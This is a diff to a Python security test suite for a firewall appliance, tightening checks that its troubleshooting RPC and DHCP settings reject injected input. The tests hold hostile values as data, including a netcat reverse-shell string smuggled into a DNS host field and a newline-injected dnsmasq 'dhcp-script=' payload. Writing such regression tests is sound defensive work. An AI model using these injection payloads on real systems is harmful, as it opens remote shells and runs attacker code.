@@ -15,6 +15,7 @@ import json
 import fnmatch
 
 from pathlib import Path
+from jsonrpc.proxy import JSONRPCException
 
 from tests.common import NGFWTestCase
 import runtests.test_registry as test_registry
@@ -88,6 +89,10 @@ EXPECTED = {
 def get_iface():
     return global_functions.uvmContext.networkManager().getNetworkSettings()["interfaces"]["list"][0]["symbolicDev"]
 
+def troubleshooting_rpc_error_text(exception):
+    rpc_error = getattr(exception, "error", None)
+    return json.dumps(rpc_error, sort_keys=True) if rpc_error is not None else str(exception)
+
 def run_exploit_test(command, base_args, key):
     failures = []
 
@@ -95,15 +100,21 @@ def run_exploit_test(command, base_args, key):
         modified = copy.deepcopy(base_args)
         modified[key] = exploit
 
-        result = global_functions.uvmContext.networkManager().runTroubleshooting(command, modified)
-        time.sleep(3)
-
         try:
-            assert result is None, (
-                f"Exploit succeeded for {command}, key={key}, exploit={exploit}"
-            )
-        except AssertionError as e:
-            failures.append(str(e))
+            result = global_functions.uvmContext.networkManager().runTroubleshooting(command, modified)
+        except JSONRPCException as e:
+            expected_error = f"Invalid arguments for troubleshooting command {command}"
+            if expected_error not in troubleshooting_rpc_error_text(e):
+                failures.append(f"Unexpected RPC error for {command}, key={key}: {e.error}")
+            continue
+        except Exception as e:
+            failures.append(f"Unexpected error type for {command}, key={key}: {e}")
+            continue
+
+        if result is None:
+            failures.append(f"Invalid input returned null instead of an RPC error for {command}, key={key}")
+        else:
+            failures.append(f"Exploit succeeded for {command}, key={key}, exploit={exploit}")
 
     # After looping all exploits, fail once if anything failed
     if failures:
@@ -665,8 +676,12 @@ def get_troubleshooting_output(command=None, arguments={}):
     output_reader = None
     try:
         output_reader = global_functions.uvmContext.networkManager().runTroubleshooting(command, arguments)
-    except:
-        assert False, "could not run command"
+    except JSONRPCException as e:
+        expected_error = f"Invalid arguments for troubleshooting command {command}"
+        assert expected_error in troubleshooting_rpc_error_text(e), (
+            f"Unexpected RPC error for {command}: {e.error}"
+        )
+        return "runTroubleshooting returned None (likely blocked or errored)"
 
 
     if output_reader is None:
@@ -3240,9 +3255,11 @@ server=dynupdate.no-ip.com
         Verify argument exploit is not possible in runTroubleshooting functionality
         """
         # runTroubleshooting using arguments matching suspicious characters
-        execResult = global_functions.uvmContext.networkManager().runTroubleshooting("DNS", { "HOST": "1&nc 192.168.56.129:3333 -e /bin/bash" })
-        time.sleep(3)
-        assert(execResult == None)
+        with pytest.raises(JSONRPCException) as error:
+            global_functions.uvmContext.networkManager().runTroubleshooting(
+                "DNS", { "HOST": "1&nc 192.168.56.129:3333 -e /bin/bash" }
+            )
+        assert "Invalid arguments for troubleshooting command DNS" in troubleshooting_rpc_error_text(error.value)
 
         # runTroubleshooting using valid arguments
         execResult = global_functions.uvmContext.networkManager().runTroubleshooting("DNS", { "HOST": "amazon.com" })
@@ -3461,6 +3478,83 @@ server=dynupdate.no-ip.com
         }
         run_valid_test("TRACE", base_args)
 
+    def test_821_runts_TRACE_canonical_argument_and_blank_interface(self):
+        """
+        Verify the canonical tcpdump argument key is accepted and an unused
+        blank interface is accepted in advanced mode.
+        """
+        args = {
+            "TIMEOUT": "5",
+            "MODE": "advanced",
+            "HOST": "any",
+            "HOST_PORT": "",
+            "INTERFACE": "",
+            "FILENAME": "test-canonical-args.pcap",
+            "TRACE_ARGUMENTS": "-n -s 23456",
+        }
+        run_valid_test("TRACE", args)
+
+    def test_822_runts_TRACE_duplicate_argument_names_rejected(self):
+        """
+        Supplying both the old and Vue argument names must not make their
+        iteration order choose which tcpdump argument value is used.
+        """
+        args = {
+            "TIMEOUT": "1",
+            "MODE": "advanced",
+            "HOST": "any",
+            "HOST_PORT": "",
+            "INTERFACE": get_iface(),
+            "FILENAME": "test-vue-alias.pcap",
+            "TRACE_ARGUMENTS": "-n -s 23456",
+            "TCPDUMP_ARGUMENTS": "-n -s 23456",
+        }
+        with pytest.raises(JSONRPCException) as error:
+            global_functions.uvmContext.networkManager().runTroubleshooting("TRACE", args)
+        assert "Duplicate argument in troubleshooting request for TRACE" in troubleshooting_rpc_error_text(error.value)
+
+    def test_823_runts_TRACE_legacy_argument_alias_blocks_exploits(self):
+        """
+        Verify the legacy argument alias receives the same security validation
+        as TRACE_ARGUMENTS.
+        """
+        base_args = {
+            "TIMEOUT": "10",
+            "HOST": "any",
+            "INTERFACE": get_iface(),
+            "FILENAME": "test.pcap",
+            "TCPDUMP_ARGUMENTS": "-n -s 23456",
+            "MODE": "advanced"
+        }
+        run_exploit_test("TRACE", base_args, "TCPDUMP_ARGUMENTS")
+
+    def test_824_runts_TRACE_legacy_argument_alias_valid(self):
+        """
+        Keep compatibility for callers still using the former Vue argument key.
+        """
+        args = {
+            "TIMEOUT": "5",
+            "MODE": "advanced",
+            "FILENAME": "test-legacy-alias.pcap",
+            "TCPDUMP_ARGUMENTS": "-n -s 23456",
+        }
+        run_valid_test("TRACE", args)
+
+    def test_825_runts_TRACE_legacy_alias_forbidden_tcpdump_flag_rejected(self):
+        """
+        Verify the legacy alias reaches tcpdump flag validation, not just the
+        general argument allowlist.
+        """
+        args = {
+            "TIMEOUT": "5",
+            "MODE": "advanced",
+            "FILENAME": "test-legacy-alias.pcap",
+            "TCPDUMP_ARGUMENTS": "-n -z",
+        }
+        with pytest.raises(JSONRPCException) as error:
+            global_functions.uvmContext.networkManager().runTroubleshooting("TRACE", args)
+        assert "Invalid arguments for troubleshooting command TRACE" in troubleshooting_rpc_error_text(error.value)
+
     def test_081_static_route_nexthop_injection_blocked(self):
         """
         Verify that shell metacharacters in static route nextHop fields
@@ -3655,8 +3749,8 @@ server=dynupdate.no-ip.com
         Fields covered (TIER B - dnsmasq config-file injection RCE):
           - DnsLocalServer.domain         (HOSTNAME)
           - DhcpStaticEntry.macAddress    (MAC_ADDRESS)
-          - DhcpStaticEntry.description   (SIMPLE_TEXT)
-          - DhcpRelay.description         (SIMPLE_TEXT)
+          - DhcpStaticEntry.description   (SIMPLE_TEXT + exact literal allowlist)
+          - DhcpRelay.description         (SIMPLE_TEXT + exact literal allowlist)
 
         All sinks land in /etc/dnsmasq.conf or /etc/dnsmasq.d/* where dnsmasq's
         dhcp-script= / dhcp-luascript= / lease-change-script= directives trigger
@@ -3695,6 +3789,20 @@ server=dynupdate.no-ip.com
             global_functions.uvmContext.networkManager().setNetworkSettings(positive)
             baseline = global_functions.uvmContext.networkManager().getNetworkSettings()
 
+            # Only the exact compatibility literals bypass SIMPLE_TEXT.
+            description_collections = ("staticDhcpEntries", "dhcpRelays")
+            for collection in description_collections:
+                for description in ("[no description]", "*"):
+                    allowed = copy.deepcopy(baseline)
+                    allowed[collection]["list"][0]["description"] = description
+                    global_functions.uvmContext.networkManager().setNetworkSettings(allowed)
+                    saved = global_functions.uvmContext.networkManager().getNetworkSettings()
+                    assert saved[collection]["list"][0]["description"] == description, (
+                        f"{collection}.description failed to round-trip exact "
+                        f"allowlist value {description!r}"
+                    )
+                    baseline = saved
+
             # Negative: newline-injected dhcp-script= payload is rejected for each field.
             INJECT = "\ndhcp-script=/tmp/evil"
             negative_cases = [
@@ -3703,6 +3811,12 @@ server=dynupdate.no-ip.com
                 ("staticDhcpEntries.0.description",         "evil" + INJECT),
                 ("dhcpRelays.0.description",                "evil" + INJECT),
             ]
+            # The allowlist does not accept patterns or literals with appended text.
+            negative_cases.extend(
+                (f"{collection}.0.description", description)
+                for collection in description_collections
+                for description in ("**", "[no description] extra")
+            )
             for path, payload in negative_cases:
                 bad = copy.deepcopy(baseline)
                 # Navigate the dotted path and set the leaf.
